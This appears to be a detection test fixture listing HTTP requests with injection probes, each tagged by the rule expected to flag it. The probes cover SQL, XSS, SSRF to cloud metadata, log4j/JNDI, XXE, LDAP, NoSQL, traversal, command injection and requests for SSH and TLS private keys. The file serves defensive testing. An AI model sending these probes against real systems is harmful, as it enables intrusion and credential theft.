+sqli.inline-comment-query	GET /view?v=1+union/**/select+null
+sqli.union-select-body	POST /view	Content-Type: application/x-www-form-urlencoded	BODY v=1+union/**/select+null
+sqli.information-schema-query	GET /view?v=select+name+from+information_schema.tables
+sqli.information-schema-body	POST /view	Content-Type: application/x-www-form-urlencoded	BODY v=select+name+from+information_schema.tables
+sqli.sqlite-master-query	GET /view?v=select+name+from+sqlite_master
+sqli.sqlite-master-body	POST /view	Content-Type: application/x-www-form-urlencoded	BODY v=select+name+from+sqlite_master
+sqli.and-sleep-query	GET /view?v=1+and+sleep(1)
+sqli.and-sleep-body	POST /view	Content-Type: application/x-www-form-urlencoded	BODY v=1+and+sleep(1)
+sqli.pipe-sleep-sp-query	GET /view?v=1%7Csleep+(1)
+sqli.pipe-sleep-sp-body	POST /view	Content-Type: application/x-www-form-urlencoded	BODY v=1%7Csleep+(1)
+sqli.benchmark-query	GET /view?v=1+and+benchmark(1,1)
+sqli.benchmark-body	POST /view	Content-Type: application/x-www-form-urlencoded	BODY v=1+and+benchmark(1,1)
+sqli.load-file-query	GET /view?v=load_file('/a')
+sqli.load-file-body	POST /view	Content-Type: application/x-www-form-urlencoded	BODY v=load_file('/a')
+sqli.plus-sleep-query	GET /view?v=x'%2Bsleep(1)%2B'
+sqli.plus-sleep-body	POST /view	Content-Type: application/x-www-form-urlencoded	BODY v=x'%2Bsleep(1)%2B'
+sqli.quoted-equals-query	GET /view?v=x'='y
+sqli.inline-comment-query	GET /view?v=1/**/and/**/1
+xss.close-tag-query	GET /view?v=%3Cscript%3Efixture()%3C/script%3E
+xss.script-tag-body	POST /view	Content-Type: application/x-www-form-urlencoded	BODY v=%3Cscript%3Efixture()%3C/script%3E
+xss.script-tag-query	GET /view?v=%3CScRiPt+src=//www.fixture.example/a.js%3E
+xss.script-tag-body	POST /view	Content-Type: application/x-www-form-urlencoded	BODY v=%3CScRiPt+src=//www.fixture.example/a.js%3E
+xss.close-tag-query	GET /view?v=%3Cscript/x%3Efixture()%3C/script%3E
+xss.script-tag-body	POST /view	Content-Type: application/x-www-form-urlencoded	BODY v=%3Cscript/x%3Efixture()%3C/script%3E
+xss.event-onerror-query	GET /view?v=%3Cimg+src=x+onerror=fixture()%3E
+xss.event-onerror-body	POST /view	Content-Type: application/x-www-form-urlencoded	BODY v=%3Cimg+src=x+onerror=fixture()%3E
+xss.img-probe-query	GET /view?v=%3Cimg/src=x/onerror=fixture()%3E
+xss.img-probe-body	POST /view	Content-Type: application/x-www-form-urlencoded	BODY v=%3Cimg/src=x/onerror=fixture()%3E
+xss.event-onerror-query	GET /view?v=%3Cimg+alt=a+src=x+onerror=fixture()%3E
+xss.event-onerror-body	POST /view	Content-Type: application/x-www-form-urlencoded	BODY v=%3Cimg+alt=a+src=x+onerror=fixture()%3E
+xss.event-onload-query	GET /view?v=%3Csvg/onload=fixture()%3E
+xss.event-onload-body	POST /view	Content-Type: application/x-www-form-urlencoded	BODY v=%3Csvg/onload=fixture()%3E
+xss.event-onload-query	GET /view?v=%3Csvg+onload=fixture()%3E
+xss.event-onload-body	POST /view	Content-Type: application/x-www-form-urlencoded	BODY v=%3Csvg+onload=fixture()%3E
+xss.body-tag-query	GET /view?v=%3Cbody+onload=fixture()%3E
+xss.event-onload-body	POST /view	Content-Type: application/x-www-form-urlencoded	BODY v=%3Cbody+onload=fixture()%3E
+xss.close-tag-query	GET /view?v=%3Cp+onmouseover=fixture()%3Ea%3C/p%3E
+xss.event-onmouseover-body	POST /view	Content-Type: application/x-www-form-urlencoded	BODY v=%3Cp+onmouseover=fixture()%3Ea%3C/p%3E
+xss.event-onfocus-query	GET /view?v=%3Cinput+onfocus=fixture()+autofocus%3E
+xss.event-onfocus-body	POST /view	Content-Type: application/x-www-form-urlencoded	BODY v=%3Cinput+onfocus=fixture()+autofocus%3E
+xss.js-scheme-query	GET /view?v=javascript:fixture()
+xss.anchor-href-query	GET /view?v=%3Ca+href=javascript:fixture()%3Ea%3C/a%3E
+xss.anchor-href-query	GET /view?v=%3Ca+href=https://other.example/%3Efixture%3C/a%3E
+xss.iframe-tag-query	GET /view?v=%3Ciframe+src=//other.example/%3E
+xss.object-tag-query	GET /view?v=%3Cobject+data=//other.example/a%3E
+xss.embed-tag-query	GET /view?v=%3Cembed+src=//other.example/a%3E
+xss.form-tag-query	GET /view?v=%3Cform+action=//other.example/%3E%3Cinput+name=a%3E
+xss.base-tag-query	GET /view?v=%3Cbase+href=//other.example/%3E
+xss.base-tag-body	POST /view	Content-Type: application/x-www-form-urlencoded	BODY v=%3Cbase+href=//other.example/%3E
+xss.link-tag-query	GET /view?v=%3Clink+rel=stylesheet+href=//other.example/a.css%3E
+xss.meta-refresh-query	GET /view?v=%3Cmeta+http-equiv=refresh+content=0%3Burl=//other.example/%3E
+xss.meta-refresh-body	POST /view	Content-Type: application/x-www-form-urlencoded	BODY v=%3Cmeta+http-equiv=refresh+content=0%3Burl=//other.example/%3E
+xss.meta-refresh-query	GET /view?v=%3Cmeta+content=0%3Burl=//other.example/+http-equiv=refresh%3E
+xss.meta-refresh-body !comment	POST /view	Content-Type: application/x-www-form-urlencoded	BODY v=%3Cmeta+content=0%3Burl=//other.example/+http-equiv=refresh%3E
+xss.close-tag-query	GET /view?v=%3Cstyle%3Ebody%7Bcolor:red%7D%3C/style%3E
+xss.bold-tag-query	GET /view?v=%3Cb%3Ehello%3C/b%3E
+xss.close-tag-query	GET /view?v=%3Ci%3Ehello%3C/i%3E
+xss.close-tag-query	GET /view?v=%3Cu%3Ehello%3C/u%3E
+xss.close-tag-query	GET /view?v=%3Cs%3Ehello%3C/s%3E
+xss.paragraph-tag-query	GET /view?v=%3Cp%3Ehello
+xss.paragraph-tag-query	GET /view?v=%3Cp+class=%22note%22%3Ehello
+xss.h1-tag-query	GET /view?v=%3Ch1%3Ehello
+xss.h2-tag-query	GET /view?v=%3Ch2%3Ehello
+xss.close-tag-query	GET /view?v=%3Cdiv+class=a%3Ehello%3C/div%3E
+xss.span-tag-query	GET /view?v=%3Cspan+class=a%3Ehello
+xss.break-tag-query	GET /view?v=%3Cbr%3E
+xss.rule-tag-query	GET /view?v=%3Chr%3E
+xss.close-tag-query	GET /view?v=%3Cem%3Ehello%3C/em%3E
+xss.strong-tag-query	GET /view?v=%3Cstrong%3Ehello
+xss.pre-tag-query	GET /view?v=%3Cpre%3Ehello
+xss.table-tag-query	GET /view?v=%3Ctable%3E%3Ctr%3E%3Ctd%3Ea
+xss.font-tag-query	GET /view?v=%3Cfont+color=red%3Ehello
+xss.center-tag-query	GET /view?v=%3Ccenter%3Ehello
+xss.details-tag-query	GET /view?v=%3Cdetails+open%3Ehello
+xss.video-tag-query	GET /view?v=%3Cvideo+src=a%3E
+xss.audio-tag-query	GET /view?v=%3Caudio+src=a%3E
+xss.button-tag-query	GET /view?v=%3Cbutton%3Ea
+xss.textarea-tag-query	GET /view?v=%3Ctextarea%3Ea
+xss.marquee-tag-query	GET /view?v=%3Cmarquee%3Ea
+xss.math-tag-query	GET /view?v=%3Cmath%3E%3Ca%3E
+xss.close-tag-query	GET /view?v=%3C/title%3E
+xss.close-tag-query	GET /view?v=%3C/textarea%3E
+xss.attr-break-dquote-query	GET /view?v=%22%3E%3Cx-probe%3E
+xss.attr-break-quote-query	GET /view?v='%3E%3Cx-probe%3E
+xss.attr-break-quote-query	GET /view?v=%22'%3E%3Cx-probe%3E
+xss.document-cookie-query	GET /view?v=document.cookie
+xss.document-cookie-body	POST /view	Content-Type: application/x-www-form-urlencoded	BODY v=document.cookie
+xss.entity-script-query	GET /view?v=%26lt%3Bscript%26gt%3Bfixture()%26lt%3B/script%26gt%3B
+xss.entity-script-body	POST /view	Content-Type: application/x-www-form-urlencoded	BODY v=%26lt%3Bscript%26gt%3Bfixture()%26lt%3B/script%26gt%3B
+xss.entity-dec-script-query	GET /view?v=%26%2360%3Bscript%26%2362%3B
+xss.entity-dec-script-body	POST /view	Content-Type: application/x-www-form-urlencoded	BODY v=%26%2360%3Bscript%26%2362%3B
+xss.entity-hex-script-query	GET /view?v=%26%23x3c%3Bscript%26%23x3e%3B
+xss.entity-hex-script-body	POST /view	Content-Type: application/x-www-form-urlencoded	BODY v=%26%23x3c%3Bscript%26%23x3e%3B
+rfi.value-http-digit-1-query	GET /view?v=http://127.0.0.1/admin
+ssrf.local-host	POST /view	Content-Type: application/x-www-form-urlencoded	BODY v=http://127.0.0.1/admin
+rfi.value-http-digit-1-query	GET /view?v=http://127.0.0.1:8080/
+ssrf.local-host	POST /view	Content-Type: application/x-www-form-urlencoded	BODY v=http://127.0.0.1:8080/
+ssrf.local-host	GET /view?v=http://localhost/admin
+ssrf.local-host	POST /view	Content-Type: application/x-www-form-urlencoded	BODY v=http://localhost/admin
+ssrf.local-host	GET /view?v=http://localhost.:80/
+ssrf.local-host	POST /view	Content-Type: application/x-www-form-urlencoded	BODY v=http://localhost.:80/
+ssrf.local-host	GET /view?v=http://app.localhost/
+ssrf.local-host	POST /view	Content-Type: application/x-www-form-urlencoded	BODY v=http://app.localhost/
+rfi.value-http-digit-1-query	GET /view?v=http://127.1/
+ssrf.local-host	POST /view	Content-Type: application/x-www-form-urlencoded	BODY v=http://127.1/
+rfi.value-http-digit-2-query	GET /view?v=http://2130706433/
+ssrf.local-host	POST /view	Content-Type: application/x-www-form-urlencoded	BODY v=http://2130706433/
+rfi.value-http-digit-0-query	GET /view?v=http://0x7f000001/
+ssrf.local-host	POST /view	Content-Type: application/x-www-form-urlencoded	BODY v=http://0x7f000001/
+rfi.value-http-digit-0-query	GET /view?v=http://0177.0.0.1/
+ssrf.local-host	POST /view	Content-Type: application/x-www-form-urlencoded	BODY v=http://0177.0.0.1/
+ssrf.local-host	GET /view?v=http://[::1]/
+ssrf.local-host	POST /view	Content-Type: application/x-www-form-urlencoded	BODY v=http://[::1]/
+ssrf.local-host	GET /view?v=http://[::ffff:127.0.0.1]/
+ssrf.local-host	POST /view	Content-Type: application/x-www-form-urlencoded	BODY v=http://[::ffff:127.0.0.1]/
+rfi.value-http-digit-0-query	GET /view?v=http://0.0.0.0/
+ssrf.local-host	POST /view	Content-Type: application/x-www-form-urlencoded	BODY v=http://0.0.0.0/
+rfi.value-http-digit-1-query	GET /view?v=http://169.254.169.254/latest/meta-data/
+ssrf.local-host	POST /view	Content-Type: application/x-www-form-urlencoded	BODY v=http://169.254.169.254/latest/meta-data/
+ssrf.local-host	GET /view?v=http://user:pass@127.0.0.1/
+ssrf.local-host	POST /view	Content-Type: application/x-www-form-urlencoded	BODY v=http://user:pass@127.0.0.1/
+rfi.value-http-digit-1-query	GET /view?v=http:///127.0.0.1/
+ssrf.local-host	POST /view	Content-Type: application/x-www-form-urlencoded	BODY v=http:///127.0.0.1/
+ssrf.local-host	GET /view?v=//127.0.0.1/a
+ssrf.local-host	POST /view	Content-Type: application/x-www-form-urlencoded	BODY v=//127.0.0.1/a
+ssrf.metadata-name-aws-query	GET /view?v=http://instance-data/latest/
+ssrf.metadata-name-aws-body	POST /view	Content-Type: application/x-www-form-urlencoded	BODY v=http://instance-data/latest/
+ssrf.metadata-name-short-query	GET /view?v=http://metadata/computeMetadata/
+ssrf.metadata-name-short-body	POST /view	Content-Type: application/x-www-form-urlencoded	BODY v=http://metadata/computeMetadata/
+ssrf.metadata-google-query	GET /view?v=http://metadata.google.internal/
+ssrf.metadata-google-body	POST /view	Content-Type: application/x-www-form-urlencoded	BODY v=http://metadata.google.internal/
+rfi.value-http-digit-1-query	GET /view?v=http://100.100.100.200/latest/
+ssrf.metadata-alibaba-body	POST /view	Content-Type: application/x-www-form-urlencoded	BODY v=http://100.100.100.200/latest/
+ssrf.local-host	GET /view?v=gopher://localhost:0/
+ssrf.local-host	POST /view	Content-Type: application/x-www-form-urlencoded	BODY v=gopher://localhost:0/
+ssrf.local-host	GET /view?v=dict://localhost:0/
+ssrf.local-host	POST /view	Content-Type: application/x-www-form-urlencoded	BODY v=dict://localhost:0/
+ssrf.scheme-jar-query	GET /view?v=jar:http://files.fixture.example/a.jar!/
+ssrf.scheme-jar-body	POST /view	Content-Type: application/x-www-form-urlencoded	BODY v=jar:http://files.fixture.example/a.jar!/
+ssrf.scheme-netdoc-query	GET /view?v=netdoc:/a
+ssrf.scheme-netdoc-body	POST /view	Content-Type: application/x-www-form-urlencoded	BODY v=netdoc:/a
+rfi.value-https-digit-1-query	GET /view?v=https://192.0.2.10/note.txt
+rfi.value-http-digit-1-query	GET /view?v=http://192.0.2.10/note.txt
+rfi.value-ftp-query	GET /view?v=ftp://files.fixture.example/a
+rfi.value-ftp-body	POST /view	Content-Type: application/x-www-form-urlencoded	BODY v=ftp://files.fixture.example/a
+rfi.data-text-plain-query	GET /view?v=data:text/plain,fixture
+rfi.scheme-data-query	GET /view?v=data://text/plain,fixture
+rfi.scheme-data-body	POST /view	Content-Type: application/x-www-form-urlencoded	BODY v=data://text/plain,fixture
+traversal.lfi-expect-wrapper-query	GET /view?v=expect://fixture
+traversal.lfi-expect-wrapper-body	POST /view	Content-Type: application/x-www-form-urlencoded	BODY v=expect://fixture
+rfi.value-unc-query	GET /view?v=%5C%5Cfiles.fixture.example%5Cshare%5Ca.txt
+ssti.probe-curly-open-query	GET /view?v=%7B%7B7*7%7D%7D
+ssti.probe-curly-body	POST /view	Content-Type: application/x-www-form-urlencoded	BODY v=%7B%7B7*7%7D%7D
+ssti.probe-curly-open-query	GET /view?v=%7B%7B7*7*7%7D%7D
+ssti.probe-curly-open-body	POST /view	Content-Type: application/x-www-form-urlencoded	BODY v=%7B%7B7*7*7%7D%7D
+ssti.probe-dollar-open-query	GET /view?v=$%7B7*7%7D
+ssti.probe-dollar-body	POST /view	Content-Type: application/x-www-form-urlencoded	BODY v=$%7B7*7%7D
+ssti.probe-hash-open-query	GET /view?v=%23%7B7*7%7D
+ssti.probe-hash-body	POST /view	Content-Type: application/x-www-form-urlencoded	BODY v=%23%7B7*7%7D
+ssti.probe-erb-query	GET /view?v=%3C%25=+7*7+%25%3E
+ssti.probe-erb-body	POST /view	Content-Type: application/x-www-form-urlencoded	BODY v=%3C%25=+7*7+%25%3E
+ssti.block-open-query	GET /view?v=%7B%25if+x%25%7Dy%7B%25endif%25%7D
+ssti.block-open-query	GET /view?v=%7B%25print(x)%25%7D
+ssti.block-print-body	POST /view	Content-Type: application/x-www-form-urlencoded	BODY v=%7B%25print(x)%25%7D
+ssti.jndi-lookup-query	GET /view?v=$%7Bjndi:ldap://files.fixture.example/a%7D
+ssti.jndi-lookup-body	POST /view	Content-Type: application/x-www-form-urlencoded	BODY v=$%7Bjndi:ldap://files.fixture.example/a%7D
+ssti.log4j-lower-query	GET /view?v=$%7B$%7Blower:j%7Dndi:a%7D
+ssti.log4j-lower-body	POST /view	Content-Type: application/x-www-form-urlencoded	BODY v=$%7B$%7Blower:j%7Dndi:a%7D
+ssti.java-forname-quote-query	GET /view?v=''.getClass().forName('demo.Name')
+ssti.java-forname-quote-body	POST /view	Content-Type: application/x-www-form-urlencoded	BODY v=''.getClass().forName('demo.Name')
+ssti.spel-type-java-query	GET /view?v=T(java.lang.Math).max(2,3)
+ssti.spel-type-java-body	POST /view	Content-Type: application/x-www-form-urlencoded	BODY v=T(java.lang.Math).max(2,3)
+ssti.java-getclass-call-query	GET /view?v=x.getClass().getMethod('size')
+ssti.java-getclass-call-body	POST /view	Content-Type: application/x-www-form-urlencoded	BODY v=x.getClass().getMethod('size')
+ssrf.scheme-file-query	GET /view?v=%3C!DOCTYPE+d+[%3C!ENTITY+p+SYSTEM+%22file:///dev/null%22%3E]%3E
+ssrf.scheme-file-body	POST /view	Content-Type: application/x-www-form-urlencoded	BODY v=%3C!DOCTYPE+d+[%3C!ENTITY+p+SYSTEM+%22file:///dev/null%22%3E]%3E
+xxe.external-entity	GET /view?v=%3C!ENTITY+%25+p+SYSTEM+%22http://files.fixture.example/a.dtd%22%3E
+xxe.external-entity	POST /view	Content-Type: application/x-www-form-urlencoded	BODY v=%3C!ENTITY+%25+p+SYSTEM+%22http://files.fixture.example/a.dtd%22%3E
+xxe.external-entity	GET /view?v=%3C!ENTITY+p+PUBLIC+%22a%22+%22b%22%3E
+xxe.external-entity !twice	POST /view	Content-Type: application/x-www-form-urlencoded	BODY v=%3C!ENTITY+p+PUBLIC+%22a%22+%22b%22%3E
+xxe.system-drive-c-dquote-query	GET /view?v=%3C!DOCTYPE+item+SYSTEM+%22c:%5Cdata%5Citem.dtd%22%3E
+xxe.system-drive-c-dquote-body	POST /view	Content-Type: application/x-www-form-urlencoded	BODY v=%3C!DOCTYPE+item+SYSTEM+%22c:%5Cdata%5Citem.dtd%22%3E
+ssi.include-query	GET /view?v=%3C!--%23include+virtual=%22/footer.html%22+--%3E
+ssi.include-body	POST /view	Content-Type: application/x-www-form-urlencoded	BODY v=%3C!--%23include+virtual=%22/footer.html%22+--%3E
+ssi.echo-query	GET /view?v=%3C!--%23echo+var=%22DATE_LOCAL%22+--%3E
+ssi.echo-body	POST /view	Content-Type: application/x-www-form-urlencoded	BODY v=%3C!--%23echo+var=%22DATE_LOCAL%22+--%3E
+ldap.close-uid-query	GET /view?v=fixture*)(uid=*
+ldap.close-uid-body	POST /view	Content-Type: application/x-www-form-urlencoded	BODY v=fixture*)(uid=*
+ldap.close-open-or-query	GET /view?v=fixture)(%7C(cn=*
+ldap.close-open-or-body	POST /view	Content-Type: application/x-www-form-urlencoded	BODY v=fixture)(%7C(cn=*
+ldap.star-close-twice-query	GET /view?v=fixture*))
+ldap.star-close-twice-body	POST /view	Content-Type: application/x-www-form-urlencoded	BODY v=fixture*))
+sqli.quoted-equals-query	GET /view?v=x'+or+''='
+xpath.tautology-empty-body	POST /view	Content-Type: application/x-www-form-urlencoded	BODY v=x'+or+''='
+sqli.quoted-equals-query	GET /view?v=x'+or+count(/*)=1+or+'a'='b
+xpath.count-root-body	POST /view	Content-Type: application/x-www-form-urlencoded	BODY v=x'+or+count(/*)=1+or+'a'='b
+xpath.name-root-query	GET /view?v=1+and+string-length(name(/*[1]))=4
+xpath.name-root-body	POST /view	Content-Type: application/x-www-form-urlencoded	BODY v=1+and+string-length(name(/*[1]))=4
+deser.php-object-0-query	GET /view?v=O:7:%22Fixture%22:0:%7B%7D
+deser.php-object-0-body	POST /view	Content-Type: application/x-www-form-urlencoded	BODY v=O:7:%22Fixture%22:0:%7B%7D
+deser.java-base64-object-query	GET /view?v=rO0ABXNyAAdGaXh0dXJl
+deser.java-base64-object-body	POST /view	Content-Type: application/x-www-form-urlencoded	BODY v=rO0ABXNyAAdGaXh0dXJl
+nosql.key-where-query	GET /view?v=%7B%22$where%22:%22true%22%7D
+nosql.key-where-body	POST /view	Content-Type: application/x-www-form-urlencoded	BODY v=%7B%22$where%22:%22true%22%7D
+nosql.key-ne-query	GET /view?v=%7B%22$ne%22:null%7D
+nosql.key-ne-body	POST /view	Content-Type: application/x-www-form-urlencoded	BODY v=%7B%22$ne%22:null%7D
+secretfile.dot-key-end	GET /view?v=server.key
+secretfile.dot-key-end	POST /view	Content-Type: application/x-www-form-urlencoded	BODY v=server.key
+secretfile.dot-pem-end	GET /view?v=certs/server.pem
+secretfile.dot-pem-end	POST /view	Content-Type: application/x-www-form-urlencoded	BODY v=certs/server.pem
+secretfile.dot-pfx-end	GET /view?v=backup/site.pfx
+secretfile.dot-pfx-end	POST /view	Content-Type: application/x-www-form-urlencoded	BODY v=backup/site.pfx
+secretfile.id-rsa-query	GET /view?v=~/.ssh/id_rsa
+secretfile.id-rsa-body	POST /view	Content-Type: application/x-www-form-urlencoded	BODY v=~/.ssh/id_rsa
+secretfile.ssh-dir-query	GET /view?v=/home/fixture/.ssh/authorized_keys
+secretfile.ssh-dir-body	POST /view	Content-Type: application/x-www-form-urlencoded	BODY v=/home/fixture/.ssh/authorized_keys
+secretfile.web-config-query	GET /view?v=web.config
+secretfile.appsettings-json-query	GET /view?v=appsettings.json
+secretfile.dot-pem-end	GET /view?v=privkey.pem
+secretfile.dot-pem-end	POST /view	Content-Type: application/x-www-form-urlencoded	BODY v=privkey.pem
+secretfile.dot-pem-end	GET /view?v=/etc/letsencrypt/live/a/privkey.pem
+secretfile.dot-pem-end	POST /view	Content-Type: application/x-www-form-urlencoded	BODY v=/etc/letsencrypt/live/a/privkey.pem
+secretfile.htpasswd-query	GET /view?v=/.htpasswd
+webshell.php-eval-input-query	GET /view?v=eval($_fixture
+webshell.php-eval-input-body	POST /view	Content-Type: application/x-www-form-urlencoded	BODY v=eval($_fixture
+request.field-name !twice	GET /search?q%20=shoes
+traversal.dotdot-slash-twice-body	POST /api/v1/files	Content-Type: application/json	BODY {"file":"../../notes.txt"}
+cmdi.pipe-sp-type-arg-body	POST /api/v1/files	Content-Type: application/json	BODY {"file":"a.txt | type notes.txt"}
+xss.script-tag-body	POST /api/v1/comments	Content-Type: application/json	BODY {"text":"<script>fixture()</script>"}
+xss.script-tag-body	POST /api/v1/comments	Content-Type: application/json	BODY {"text":"<script>fixture()"}
+ssrf.local-host	POST /api/v1/webhooks	Content-Type: application/json	BODY {"url":"http://127.1/"}
+ssrf.local-host	POST /api/v1/webhooks	Content-Type: application/json	BODYESC {"url":"http:\\/\\/localhost\\/"}
+traversal.value-etc-body	POST /api/v1/files	Content-Type: application/json	BODY {"file":"/etc/hosts"}
+sqli.quote-comment-body	POST /api/v1/files	Content-Type: application/json	BODY {"name":"x'--"}
+cmdi.pipe-sp-type-arg-body	POST /api/v1/files	Content-Type: text/plain	BODY see ../../notes.txt and x | type notes.txt
+traversal.dotdot-slash-path	GET /static/..%2f..%2fnotes.txt
+traversal.dotdot-semicolon-path	GET /static/..;/notes.txt
+traversal.short-name	GET /a/REPORT~1.DOC
